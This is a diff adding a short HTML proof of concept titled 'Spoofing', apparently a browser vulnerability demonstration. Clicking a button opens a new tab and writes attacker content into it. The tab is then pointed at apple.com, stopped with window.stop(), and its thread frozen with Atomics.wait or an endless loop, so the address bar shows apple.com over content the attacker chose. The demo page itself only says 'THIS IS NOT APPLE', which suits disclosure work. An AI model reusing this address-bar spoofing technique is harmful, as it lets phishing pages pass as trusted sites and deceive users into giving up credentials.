@@ -1,0 +1,72 @@
+<!doctype html>
+<html lang="en">
+  <head>
+    <meta charset="utf-8" />
+    <meta
+      name="viewport"
+      content="width=device-width, initial-scale=1, user-scalable=yes"
+    />
+    <title>Spoofing</title>
+  </head>
+  <body>
+    <button
+      id="startBtn"
+      style="
+        position: fixed;
+        top: 50%;
+        left: 50%;
+        transform: translate(-50%, -50%);
+        padding: 15px 30px;
+        font-size: 18px;
+        background: #007aff;
+        color: #fff;
+        border: none;
+        border-radius: 10px;
+        cursor: pointer;
+        z-index: 10000;
+      "
+    >
+      CLICK HERE
+    </button>
+
+    <script>
+      document.getElementById("startBtn").onclick = function () {
+        this.remove();
+        const newTab = window.open("about:blank", "_blank");
+        if (newTab) {
+          newTab.document.write(`
+        <!DOCTYPE html>
+        <html>
+        <head><title>attacker</title></head>
+        <body style="margin:0;padding:0;background:#fff;display:flex;align-items:center;justify-content:center;min-height:100vh;text-align:center;font-family:system-ui">
+          <div>
+            <h1 style="font-size:96px;font-weight:bold;color:red;margin:0 0 30px 0">THIS IS NOT APPLE</h1>
+            <p style="font-size:64px;font-weight:bold;color:#007aff;margin:20px 0">NEW TRIGGER: window.stop()</p>
+            <p style="font-size:64px;font-weight:bold;color:#007aff;margin:20px 0">Origin spoofing that automatically redirects to apple.com after the user clicks the button</p>
+          </div>
+        </body>
+        </html>
+      `);
+          newTab.document.close();
+
+          setTimeout(() => {
+            newTab.location.href = "https://apple.com";
+          }, 1);
+
+          setTimeout(() => {
+            try {
+              newTab.stop();
+            } catch (e) {}
+            try {
+              const sab = new SharedArrayBuffer(4);
+              const view = new Int32Array(sab);
+              Atomics.wait(view, 0, 0, 9999999);
+            } catch (e) {
+              while (true) {}
+            }
+          }, 600);
+        }
+      };
+    </script>
+  </body>
+</html>
